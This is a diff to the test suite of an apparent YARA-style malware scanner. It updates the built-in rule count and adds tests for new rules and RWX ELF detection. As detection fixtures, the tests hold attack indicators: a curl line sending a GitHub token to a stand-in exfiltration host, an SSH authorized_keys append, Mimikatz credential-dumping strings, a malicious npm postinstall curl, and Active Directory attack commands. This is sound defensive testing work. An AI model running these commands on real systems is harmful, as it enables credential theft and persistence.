@@ -181,7 +181,7 @@ test "fuzz_adversarial_bytes_never_panic" (seed: u64, mut random: std.Tape) {
     }
     let _ = seed
     let rep = scan_bytes_with_rules(buf.view_of(), "fuzz.bin", [])
-    assert(rep.rules_loaded == 52u64)
+    assert(rep.rules_loaded == 56u64)
     let _ = emit_json(rep)
     let txt = std.text.from_utf8_lossy(buf.view_of())
     let _ = parse_hex_pattern(txt)
@@ -211,7 +211,7 @@ test "v0.2.0 rules kerberos, secret redaction, c2, tasks, containers, amsi, macr
 test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
     let s = std.bytes.of_str("\\\\.\\pipe\\msagent_1234 SharpHound.exe sekurlsa::logonpasswords secretsdump.py DemonInit bpf_probe_write_user http://169.254.169.254/latest/meta-data/ echo k >> ~/.ssh/authorized_keys")
     let r = scan_bytes_with_rules(s.view_of(), "ops.bin", [])
-    assert(r.rules_loaded == 52u64)
+    assert(r.rules_loaded == 56u64)
     assert(has_rule(r, "BYARA-025"))
     assert(has_rule(r, "BYARA-026"))
     assert(has_rule(r, "BYARA-027"))
@@ -249,7 +249,7 @@ test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
 test "v0.4.0 sliver, anti-analysis, ci secret exfil, and k8s token rules" {
     let payload = std.bytes.of_str("sliverpb.Register\nVBoxGuest SbieDll.dll\ncurl -d $$GITHUB_TOKEN https://exfil.example\n/var/run/secrets/kubernetes.io/serviceaccount/token\n")
     let r = scan_bytes_with_rules(payload.view_of(), "drop.bin", [])
-    assert(r.rules_loaded == 52u64)
+    assert(r.rules_loaded == 56u64)
     assert(has_rule(r, "BYARA-033"))
     assert(has_rule(r, "BYARA-034"))
     assert(has_rule(r, "BYARA-035"))
@@ -270,7 +270,7 @@ test "v0.5.0 BYARA-037..040 detect preload hijack, agent creds, DYLD injection, 
     assert ids.contains("BYARA-038")
     assert ids.contains("BYARA-039")
     assert ids.contains("BYARA-040")
-    assert builtin_yara_rules().len() == 52u64
+    assert builtin_yara_rules().len() == 56u64
 
     // Single AI agent filename alone must NOT fire BYARA-038 (requires 2 of 3)
     let single = std.bytes.of_str("docs reference .claude.json only\n")
@@ -293,7 +293,7 @@ Login Data key4.db
     assert ids.contains("BYARA-042")
     assert ids.contains("BYARA-043")
     assert ids.contains("BYARA-044")
-    assert builtin_yara_rules().len() == 52u64
+    assert builtin_yara_rules().len() == 56u64
 
     // Single marker alone must NOT trigger 2-of-3 / 2-of-4 rules
     let single = std.bytes.of_str("COR_PROFILER only
@@ -318,7 +318,7 @@ __EventFilter CommandLineEventConsumer
     assert ids.contains("BYARA-046")
     assert ids.contains("BYARA-047")
     assert ids.contains("BYARA-048")
-    assert builtin_yara_rules().len() == 52u64
+    assert builtin_yara_rules().len() == 56u64
 
     let single = std.bytes.of_str("memfd_create only
 __EventFilter only
@@ -342,7 +342,7 @@ DT_RPATH /dev/shm/libx.so
     assert ids.contains("BYARA-050")
     assert ids.contains("BYARA-051")
     assert ids.contains("BYARA-052")
-    assert builtin_yara_rules().len() == 52u64
+    assert builtin_yara_rules().len() == 56u64
 
     let single = std.bytes.of_str("Invoke-Command only
 ntds.dit only
@@ -371,4 +371,65 @@ test "v0.9.0 zero-script svg html dossier escapes xss and renders entropy gauge"
     assert !html.contains("<img")
     assert html.contains("&lt;script&gt;")
     assert html.contains("BYARA-049")
+}
+
+test "v0.10.0 rwx pe/elf detection, junit xml, and BYARA-053..056" {
+    assert builtin_yara_rules().len() == 56u64
+
+    // Minimal synthetic ELF64 LE with 1 PT_LOAD segment having PF_R|PF_W|PF_X (7)
+    let elf: Vec<u8> = []
+    for _ in 0u64..120u64 { elf.push(0u8) }
+    elf[0] = 0x7Fu8; elf[1] = 0x45u8; elf[2] = 0x4Cu8; elf[3] = 0x46u8
+    elf[4] = 2u8; elf[5] = 1u8
+    elf[18] = 0x3Eu8 // x86_64
+    elf[32] = 64u8   // e_phoff = 64
+    elf[54] = 56u8   // e_phentsize = 56
+    elf[56] = 1u8    // e_phnum = 1
+    elf[64] = 1u8    // p_type = PT_LOAD
+    elf[68] = 7u8    // p_flags = PF_R | PF_W | PF_X
+    let erep = scan_bytes_with_rules(elf.view_of(), "rwx<bin>&1.elf", [])
+    assert erep.meta.format == .Elf
+    assert erep.meta.rwx_sections == 1u64
+    let saw_rwx = false
+    for m in erep.matches {
+        if m.rule_id == "BYARA-RWX-001" { saw_rwx = true }
+    }
+    assert saw_rwx
+
+    let jx = match render_report(erep, "junit") {
+        .Ok(s) => s
+        .Err(_) => ""
+    }
+    assert jx.contains("<testsuites name=\"blood-yara\">")
+    assert jx.contains("rwx&lt;bin&gt;&amp;1.elf")
+    assert jx.contains("BYARA-RWX-001")
+
+    // New built-in rule positive checks (BYARA-053..056)
+    let s53 = std.bytes.of_str("Certipy find -u user@corp.local using Rubeus asktgt")
+    let r53 = scan_bytes_with_rules(s53, "ad.txt", [])
+    let saw53 = for m in r53.matches { if m.rule_id == "BYARA-053" { break true } } else { false }
+    assert saw53
+
+    let s54 = std.bytes.of_str("SEC(\"tracepoint/syscalls/sys_enter_getdents\") bpf_probe_write_user")
+    let r54 = scan_bytes_with_rules(s54, "rk.c", [])
+    let saw54 = for m in r54.matches { if m.rule_id == "BYARA-054" { break true } } else { false }
+    assert saw54
+
+    let s55 = std.bytes.of_str("postinstall: child_process execSync curl http://example.invalid")
+    let r55 = scan_bytes_with_rules(s55, "pkg.json", [])
+    let saw55 = for m in r55.matches { if m.rule_id == "BYARA-055" { break true } } else { false }
+    assert saw55
+
+    let s56 = std.bytes.of_str("VirtualAlloc followed by RtlMoveMemory shellcode stub")
+    let r56 = scan_bytes_with_rules(s56, "ldr.py", [])
+    let saw56 = for m in r56.matches { if m.rule_id == "BYARA-056" { break true } } else { false }
+    assert saw56
+
+    // Clean file emits YARA-CLEAN junit testcase
+    let clean = scan_bytes_with_rules(std.bytes.of_str("just normal readme text"), "README.txt", [])
+    let jc = match render_report(clean, "junit") {
+        .Ok(s) => s
+        .Err(_) => ""
+    }
+    assert jc.contains("tests=\"1\" failures=\"0\"") && jc.contains("YARA-CLEAN")
 }
